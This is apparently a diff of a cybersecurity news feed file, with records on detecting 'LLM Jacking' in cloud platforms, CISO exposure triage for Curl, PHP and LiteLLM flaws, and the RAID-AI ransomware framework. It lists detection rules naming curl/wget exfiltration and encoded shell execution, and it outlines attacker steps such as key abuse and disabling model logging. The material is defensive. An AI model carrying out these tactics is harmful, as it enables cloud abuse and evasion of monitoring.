-In the event that security measures have failed, it is critical that defenders have early visibility into abuse of cloud LLM platforms. Defenders should prioritize detection of modifications to LLM accounts and services and treat any unauthorized enablement as a critical security event. In multiple incidents that Mandiant investigated, LLM services were not enabled at the time of compromise. Abuse of access keys allowed the threat actor to modify and enable LLM API services (e.g. Bedrock, Gemini API, etc.). Once enabled, the threat actor can use the APIs to generate massive bills to the organization in just minutes or hours.
-
-Google Security Operations
-
-Google Security Operations customers have access to these broad category rules and more under the Cloud Threats, Mandiant Frontline Threats, Mandiant Hunting Rules rule packs. The activity discussed in the blog post is detected in Google SecOps under the rule names:
-
-AWS Account Key Creation
-
-AWS Create New Access Key
-
-AWS Create User Account
-
-AWS Delete User Account
-
-Base64 Encoded Shell Command Execution
-
-Create and Delete Firewall in Default Network
-
-GCE Project SSH Keys
-
-GCP Service Account Key Creation
-
-GCP Create New Service Account
-
-GCP Firewall Rule Created
-
-Linux Archive Exfiltration via Curl or Wget
-
-Persistence: Compute Set Instance or Project Metadata Startup Scripts or URLs
-
-Mitigation and Remediation
-
-To prevent attackers from abusing Cloud LLM services, defenders should prioritize Identity and Access Management (IAM) and supply chain security, two of the most common pathways for gaining access to and abusing Cloud services.
-
-Credential Hygiene: Utilize a centralized secrets management platform to control the management and rotation of sensitive keys and secrets. Automation of secrets and keys can limit the lifespan of leaked credentials.
-
-Least Privilege: Ensure users and service accounts only possess the permissions necessary for their specific role and required tasks. Deny all permissions that are not explicitly required, including access to Cloud LLM services.
-
-Code Monitoring: Automate secret scanning within codebases (GitHub, Gitlab, etc.) to ensure API keys and secrets added to source code are identified and removed promptly.
-
-Routine Configuration Audits: Perform periodic comprehensive configuration audits of Cloud services to identify potential attack paths and unintended exposure of endpoints.
-
-Rate Limiting: Implement a WAF like Google’s Cloud Armor to enforce rate limiting for individual client connections.
-
-Network Allow Listing: Restrict outbound connections from Cloud services via VPC firewall rules to known IP addresses where feasible.
-
-Budget Alerts: Implement granular API quotas on LLM services to limit request volume per model. Utilize spending caps to set budgets and avoid over-spending.
-
-Multi-Factor Authentication (MFA): Enforce phishing-resistant multi-factor authentication across all cloud identity providers, management consoles, and developer platforms to ensure that stolen credentials or session tokens cannot be easily exploited.
-
-Shadow LLM Discovery: Utilize Security Posture Management tools to automatically scan your hybrid cloud environments and identify unauthorized or unmonitored tools, models, and infrastructure, ensuring complete visibility of your model footprint.
-
-Granular API Key Scopes: Restrict and segment API keys by specific model endpoints, environments (dev/prod), and usage limits to ensure a compromised token for a basic utility model cannot be used to invoke expensive, high-tier frontier models.
-
-Validation Sweep Monitoring: Monitor model gateway and API access logs for anomalous, low-volume requests (such as max_tokens=1 or zero-temperature pings). Attackers frequently use these micro-transactions for stealthy credential validation sweeps prior to launching large-scale infrastructure abuse.
-
-Vulnerability & ML Supply Chain Patching: Integrate automated vulnerability scanning (SAST/DAST/SCA) across your custom application code, containerized workloads, and machine learning dependencies (like PyTorch and Hugging Face libraries) to prevent initial access via unpatched server vulnerabilities.
-
-Gateway Patch Management: Extend vulnerability management programs to include centralized model proxy and routing gateways (e.g., LiteLLM), ensuring rapid patching against privilege escalation and authentication bypass flaws (such as CVE-2026-40217).
-
-Sandboxed Execution for Dynamic Workloads: Isolate the runtime environment in highly virtualized, process-isolated, serverless sandboxes if your LLM application is required to execute generated code or database queries dynamically.
-
-Vetted Model Repositories: Restrict and enforce model pulls and pipeline dependencies solely from trusted internal registries or approved enterprise catalogs to prevent developers from pulling compromised models containing pre-configured backdoors.
-
-Graph-Based Exposure Modeling: Implement continuous, graph-based risk prioritization that maps cloud assets, application code, and data flows to automatically identify and remediate complex, multi-hop attack paths.
-
-Adversarial Exposure Validation: Deploy automated offensive agents to continuously test external attack surfaces, uncover exposed endpoints, and simulate credential validation sweeps.
-
-Monitoring Native Cloud Audit Logs
-
-AWS: Monitor CloudTrail logs for API events from bedrock.amazonaws.com. Based on historical LLM Jacking incidents, monitor for the following API operations across the attack lifecycle:
-
-Resource Exploitation: Monitor for direct execution of the LLM via the Converse, InvokeModel, and InvokeModelWithResponseStream API operations.
-
-API Throttling & Error Spikes: Monitor for high-volume spikes in ThrottlingException, ValidationException, or ResourceNotFoundException errors, which could indicate an automated “spraying” methodology targeting cloud infrastructure.
-
-Target Scoping: Monitor potential reconnaissance activity used to discover available models via the ListFoundationModels,ListInferenceProfiles, and GetFoundationModelAvailability operations. Additionally, monitor for attempts to unlock new models in the environment via the PutUseCaseForModelAccess and CreateFoundationModelAgreement API operations.
-
-Security/Evasion: Review attempts to view, alter, or disable logging configurations to conceal prompt contents and avoid detection. Monitor the GetModelInvocationLoggingConfiguration operation, as well as PutModelInvocationLoggingConfiguration and DeleteModelInvocationLoggingConfiguration. Any calls to disable logging by non-IaC (Infrastructure as Code) principals should be treated as high severity.
-
-Automated Tooling: Analyze User-Agent strings to identify automated tools and SDKs (e.g., claude-cli, aws-sdk-rust, and aws-sdk-go-v2) interacting directly with the target cloud infrastructure.
-
-Azure: Monitor Azure Activity Logs (Control Plane) and Diagnostic Logs (Data Plane) for events associated with the Microsoft.CognitiveServices namespace. To hunt for or detect LLM Jacking incidents, monitor the following operations:
-
-Resource Exploitation: Monitor for direct execution of the LLM. In Azure, model invocations occur on the data plane and require Diagnostic Logs to be enabled. Look for high volumes of POST requests to inference endpoints such as Completions or Chat Completions APIs. On the management plane (Activity Logs), monitor for unauthorized creation of new instances via the Microsoft.CognitiveServices/accounts/deployments/write operation.
-
-Target Scoping: Monitor potential reconnaissance activity to discover available Azure LLM resources, models, and deployments via the Microsoft.CognitiveServices/accounts/read and Microsoft.CognitiveServices/accounts/deployments/read operations.
-
-Security/Evasion: Review attempts to view or modify logging configurations (to see if data plane model invocations are being recorded) via the Microsoft.Insights/diagnosticSettings/read, Microsoft.Insights/diagnosticSettings/write, or Microsoft.Insights/diagnosticSettings/delete operations.
-
-GCP: Monitor Cloud Audit Logging for calls to Gemini Enterprise Agent Platform endpoints (aiplatform.googleapis.com). Gemini Enterprise Agent Platform inference operations are contained within Data Access logs, which are disabled by default due to volume and ingestion costs. You must manually configure your IAM audit policies to track these.
-
-Enablement of Agent Platform Services: Alert on enablement of Gemini Enterprise Agent Platform services via the google.api.serviceusage.v1.ServiceUsage.EnableService method.
-
-Resource Exploitation: Monitor for direct execution of the LLM via Gemini Enterprise Agent Platform, which requires Data Access audit logging to be enabled. Look for google.cloud.aiplatform.v1.PredictionService.Predict, google.cloud.aiplatform.v1.PredictionService.GenerateContent, and google.cloud.aiplatform.v1.PredictionService.StreamGenerateContent operations.
-
-Target Scoping: Monitor potential reconnaissance activity to discover available models and endpoints via the google.cloud.aiplatform.v1.ModelService.ListModels, google.cloud.aiplatform.v1.EndpointService.ListEndpoints, and google.cloud.aiplatform.v1.PublisherModelService.ListPublisherModels API operations.
-
-Security/Evasion: Review attempts to view or alter logging and audit configurations. Monitor for operations like google.iam.v1.IAMPolicy.GetIamPolicy (to check if Data Access logs are enabled on the project/resource) or attempts to review log exports via google.logging.v2.ConfigServiceV2.ListSinks and google.logging.v2.ConfigServiceV2.GetSink.
-
-Indicators of Compromise (IOCs)
-
-To assist the wider community in hunting and identifying activity outlined in this blog post, we have included indicators of compromise (IOCs) in a GTI Collection for registered users."
 96e45f729b2b,96e45f729b2b,2026-11-02 09:55 UTC,"Attacks, Breaches & Threat Intel",ESET,ESET WeLiveSecurity,Threat Intelligence; Email and Collaboration Security; Endpoint Security; Vulnerability Management,Article,"When confusion reigns, trusted vendors must guide their SMB customers",https://www.welivesecurity.com/en/business-security/when-confusion-reigns-trusted-vendors-guide-smb-customers/,"Phishing, vulnerability exploitation, infostealers, compromised credentials, and business email compromise (BEC) are still among the most popular avenues for threat actors","Cybersecurity for smaller businesses often suffers by being either underpowered or too complex. This tension can be challenging to resolve for small IT teams that may lack an in-house cyber expert. Understanding the problem is not the same as understanding where the solution lies.
 
 Effective SMB protection demands that vendors lead their customers through a clear onboarding process – and offer practical and transparent guidance during incident response engagements.
@@ -38755,7 +39005,6 @@ The firm said it has been working “around the clock” to investigate the unau
 “We have engaged world-class third-party cybersecurity experts and are using sophisticated large language models to support a broader review of our platform’s security and strengthen our defenses,” it added.
 
 “This work extends beyond the exploited vulnerabilities to enhance our security posture across the platform.”"
-1ad966ba4452,1ad966ba4452,2026-11-02 08:00 UTC,"Attacks, Breaches & Threat Intel",NCC Group,Google News: NCC Group,Endpoint Security,Article,Global Ransomware Attacks Rise 23% in Q3,https://news.google.com/rss/articles/CBMimAFBVV95cUxOR25rNHVLU0wyTlF4aW5YQTh3T0ZfNm9FQ0czUEZiVEVSWWtvdTFiS29rLVZENFhVQlM4VWZBZjctODRBVjZvTnc4ZTVLNWRzbDdQLWM4OVlvWXNNaE5LRkEwenl5QzVad1RPazdCMVhZUGY5VVJzY0M1Qjl1emJkb00wa3NJMFNqSkU4WTJuQzVEMXJjRzBXaA?oc=5,,
 304da4608ede,304da4608ede,2026-11-02 06:27 UTC,"Attacks, Breaches & Threat Intel",,Risky Business News,Email and Collaboration Security,Podcast,Sponsored: Sublime Security on the rise of ISC calendar phishing,https://risky.biz/RBNEWSSI149/,"Risky Bulletin Podcast November 02, 2026 Sponsored: Sublime Security on the rise of ISC calendar phishing Presented by Catalin Cimpanu News Editor In this Risky Business News...","Risky Bulletin Podcast
 
 November 02, 2026
@@ -38967,105 +39216,3 @@ References
 [9] Microsoft Security Research and Microsoft Threat Intelligence, AI-driven, large-scale nation-state campaign using ARTEX enables supply chain compromise, 21 October 2026. https://www.microsoft.com/en-us/security/blog/2026/10/21/storm-0940-uses-artex-agentic-ai-connectwise-supply-chain-compromise/
 
 [10] Darktrace, Advancing the Use of Frontier AI in Cybersecurity: Darktrace Joins the OpenAI Daybreak Cyber Partner Program to Explore Defensive AI Integrations, 22 June 2026. https://www.darktrace.com/blog/advancing-the-use-of-frontier-ai-in-cybersecurity-darktrace-joins-the-openai-daybreak-cyber-partner-program-to-explore-defensive-ai-integrations"
-3abc1584b4f1,3abc1584b4f1,2026-10-30 20:21 UTC,"Attacks, Breaches & Threat Intel",,JFrog Blog,Code Security; Vulnerability Management,Article,“Are We Exposed?” What CISOs Need to Know About Their Software Risk,https://jfrog.com/blog/are-we-exposed-what-cisos-need-to-know-about-their-software-risk/,"Curl When it comes to Curl and its underlying transfer library libcurl, the threat can affect the very foundation of internet data transfer","Recent events have once again highlighted the need to quickly answer the question, “Are we exposed?”
-
-We now face threats to businesses and governments from vulnerabilities and compromises in three fundamental components used in software development: Curl, PHP, and LiteLLM.
-
-Curl
-
-When it comes to Curl and its underlying transfer library libcurl, the threat can affect the very foundation of internet data transfer. With libcurl embedded in many enterprise environments – from backend microservices and container runtimes to automated CI/CD pipelines and shell scripts – this vulnerability carries potential systemic risk. The core threat centers on high-severity flaws disclosed in October 2026, notably a high-severity HTTP/2 use-after-free issue (such as CVE-2026-92392) where a malicious upstream server handling an upload can corrupt client-side memory and, under specific conditions, trigger remote code execution or application crashes on the machine initiating the transfer. Because libcurl negotiates HTTP/2 by default for HTTPS URLs when the server supports it and applications rarely inspect what libcurl does under the hood, development stacks and automated deployment pipelines that have not upgraded to a fixed version can remain exposed to hostile external endpoints.
-
-LiteLLM
-
-Regarding LiteLLM, JFrog Security Research detected the problem within 2 hours, and the errant LiteLLM package, version 1.107.0, has already been removed from PyPI. Reflecting the open-source community ecosystem’s continually improving maturation, the package maintainers have already published a report. But from 11:39 to 13:23 UTC on October 21, 2026, software developers, agentic agents, or your build systems could have downloaded that package from PyPI, and affected Docker images remained available until 14:20 UTC. The ripple effect of a compromised package or vulnerable component getting into an environment doesn’t just impact the developers or security team. It also impacts IT Ops and, down the line, auditors. Every change impacts the whole organization. Executives, the business decision makers who determine where to invest and allocate resources, need a way to understand where they sit in this maturity. Do they have complete visibility or not?
-
-PHP
-
-In the case of PHP, two CRITICAL-severity PHP core vulnerabilities (CVE-2026-109618, CVE-2026-109619), were disclosed and referred to publicly as PHP2Shell. The bugs can allow unauthenticated remote code execution and Heartbleed-style memory disclosure in PHP itself, independent of the application running on top of it, according to public advisories. Within days, news outlets reported on the vulnerabilities, and CISA issued an alert urging organizations to patch immediately, including CNBC and the BBC, CISA.
-
-“Are We Exposed?”
-
-When a CISO wrestles with the question of “Are we exposed?”, their triage process should focus on these key issues:
-
-Is it really a threat?
-
-Where is it being used?
-
-What is the business impact?
-
-Do I have a reporting or disclosure obligation under rules or standards that apply to my organization, such as those of the U.S. Securities and Exchange Commission (SEC), PCI DSS, or, for product manufacturers, the EU Cyber Resilience Act (CRA)?
-
-Did we block it?
-
-How do we fix it?
-
-The CISO’s ability to answer these questions with confidence depends on how well they’ve integrated their tools, people, processes, and security program to provide that visibility and respond quickly to security incidents. The ability to do this, in turn, is a reflection of the maturity of their overall security program and how well they can protect, monitor, and govern the full gamut of software development operations – whether it’s on the developer’s workstation, in agentic workflows, or implemented directly by AI coding agents.
-
-A true assessment of your organization’s abilities to determine your strengths, weaknesses, opportunities, and threats is critical to providing a full 360 view of your risk posture.
-
-Hands-On Assessment Experience
-
-As a CISO, I’ve done these assessments on a number of occasions, for both new deployments and as an ongoing protective measure to help keep the business protected as new threats and vulnerabilities evolve.
-
-These assessments should be broadly based and take into account business objectives, employee capabilities, workflows, data usage, and the maturity of the infrastructure. Covering these bases should give you an accurate compass of where you are and where you need to improve.
-
-This should, of course, include your tools, but should not lead to one of the classic mistakes organizations make, which is over-focusing on tools, simply because they’re the easiest thing to measure. The other areas mentioned above are easy to overlook, but extremely important to a realistic assessment, as tools without the right people and processes won’t achieve the objective of protecting your business.
-
-JFrog’s Security Maturity Assessment
-
-Based on JFrog’s experience working with many of the Fortune 100 customers and through the expertise of our in-house security research team, we’ve actually built our own Security Maturity Assessment. It lets organizations self-assess their software supply chain security program maturity across 11 domains, based on their answers.
-
-I strongly recommend taking a few minutes out of your busy day to complete the questionnaire, as it assesses the strengths, weaknesses, opportunities, and risks in your software development operations and could help you identify where to start when it comes to ensuring you can truly answer the question: “Are we exposed?”
-
-Takeaways
-
-The question of “Are we exposed?” can be complicated and difficult to assess, but recent high-profile security incidents don’t give CISOs the luxury of taking days to come up with a reply. Corporate executives and board members need fast, accurate answers.
-
-Having complete visibility into your people, processes, workflows, tools, and dependencies gives you the leverage to protect your business under the pressure of the latest attacks. Take the first step in securing your applications by evaluating your operational maturity with JFrog’s Security Maturity Assessment or speaking with one of our domain experts today.
-
-Note: This blog content is provided for general informational and illustrative purposes. It reflects information available as of the publication date shown below and may not be updated. Examples and outcomes are illustrative; actual results may vary depending on your environment and use case. JFrog makes no representation or warranty that the content is complete, accurate, current, or suitable for your particular circumstances. You are responsible for evaluating the content before relying on it. This blog content does not modify any agreement governing your use of JFrog products or services. Product use remains subject to the applicable JFrog Subscription Agreement or other written agreement between you and JFrog."
-26a9a9104dd1,26a9a9104dd1,2026-10-30 15:53 UTC,"Attacks, Breaches & Threat Intel",,Infosecurity Magazine,AI Security; Endpoint Security,Article,New Framework Puts Ransomware Resilience for AI Systems in Focus,https://www.infosecurity-magazine.com/news/framework-ransomware-resilience-ai/,Cybersecurity leaders can now use a new framework to find and address weaknesses that could leave their AI systems vulnerable to ransomware attacks,"Cybersecurity leaders can now use a new framework to find and address weaknesses that could leave their AI systems vulnerable to ransomware attacks.
-
-The tool is the Ransomware Assessment and Incident Defense Framework for AI Systems (RAID-AI) and is fully available for anyone to use online for free.
-
-Behnaz Karimi and Yuvaraj Govindarajulu, both co-leads of the Open Worldwide Application Security Project’s (OWASP) AI Bill of Materials (AIBOM) initiative developed RAID-AI over the past two years.
-
-They had initially planned to introduce the framework at the ISC2 Security Congress, held in Denver, Colorado, between October 26 and 28. Unfortunately, visa issues prevented Karimi from attending.
-
-A Manual Ransomware Readiness Assessment for AI Systems
-
-Speaking to Infosecurity, Karimi said RAID AI focuses on ransomware attacks against AI systems, whether or not an attacker uses AI. The framework’s approach is hands-on, asking security teams to assess their own controls rather than connecting to or scanning their systems.
-
-“Right now, we are slowly seeing that ransomware attacks targeting AI systems are happening,” Karimi said.
-
-She highlighted a April 2025, a report by Zoran, Mitrovic head of engineering at Kintra Health, which detailed how ransomware actors used data poisoning techniques, as well as an alleged cyber-attack on Novo Nordisk in June 2026, where hackers claimed to have stolen AI models used by the pharmaceutical company.
-
-The RAID-AI assessment covers general cybersecurity measures alongside risks specific to AI models, data and supporting infrastructure.
-
-The framework is delivered through a web console aimed at CISOs, cybersecurity officers and security engineers.
-
-Users assess controls manually, selecting maturity levels on a scale from zero to five. The controls are organized into general and AI-specific categories, with levels such as basic, advanced and high.
-
-General controls include recovery, training and sensitive-data protection. AI-specific areas include data, tools and runtime.
-
-RAID AI maps controls to two voluntary security frameworks, the US National Institute of Standards and Technology’s (NIST) Cybersecurity Framework 2.0 (CSF 2.0) and the US Cybersecurity and Infrastructure Security Agency’s (CISA) Cybersecurity Performance Goals 2.0 (CPG 2.0).
-
-It also allows users to map adversarial attacks through three attack mapping frameworks, MITRE ATT&CK, MITRE ATLAS and NIST Adversarial.
-
-Karimi and Govindarajulu have provided comprehensive documentation, including guidelines for using the tool and an explanation of how it was developed and how maturity levels and various security scores are calculated.
-
-Future Plans: Extend Ransomware Assessments to Agentic AI Systems
-
-Organizations do not need to connect their internal systems or upload company documents to complete the assessment.
-
-Therefore, the RAID-AI assessment is not an automated audit: results depend on users’ evaluations and the tool does not independently verify an organization’s security posture.
-
-Instead, teams review their practices and enter their assessments themselves.
-
-“Ideally bringing security managers, engineers and AI-security specialists together in workshops,” Karimi told Infosecurity.
-
-The console displays the results in dashboards, including maturity views and mappings to other frameworks. Users can also download PDF reports that highlight weaknesses and help teams set priorities.
-
-Karimi said the dashboard can give senior leaders a high-level overview, while technical teams use the underlying controls to guide more detailed discussions.
-
-In the future, Karimi hopes to provide practical implementation resources, including videos and blueprints to help security engineers apply individual controls, and develop a similar tool for ransomware threats targeting agentic AI systems."
